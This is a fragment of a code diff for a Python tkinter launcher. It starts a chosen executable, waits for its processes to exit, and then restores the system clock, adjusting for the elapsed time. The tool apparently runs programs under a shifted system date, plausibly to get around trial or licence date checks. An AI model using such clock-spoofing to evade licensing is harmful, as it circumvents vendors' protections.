+            self._set_status_key("running", target_date.strftime("%d/%m/%Y"))
+            work_dir = os.path.dirname(os.path.abspath(exe_path)) or None
+            exe_name = os.path.basename(exe_path)
+            proc = subprocess.Popen([exe_path], cwd=work_dir)
+
+            if scan_2s:
+                time.sleep(8)
+                while pid_alive(proc.pid) or proc_name_alive(exe_name) or proc_name_alive(extra_proc):
+                    time.sleep(2)
+            else:
+                time.sleep(1)
+                while (proc.poll() is None) or proc_name_alive(extra_proc):
+                    time.sleep(1.5)
+
+        except Exception as exc:
+            self._set_status_key("err_launch", str(exc))
+        finally:
+            elapsed = time.monotonic() - t0
+            self._set_status_key("restoring")
+            res_key = restore_clock(orig_local, elapsed)
+            self._set_status_key(res_key)
+            self.root.after(0, self._unlock)
+
+    def _unlock(self):
+        self.busy = False
+        self.btn_start.config(state="normal")
+        self.btn_settings.config(state="normal")
+
+
+if __name__ == "__main__":
+    root = tk.Tk()
+    app = LauncherGUI(root)
+    root.mainloop()
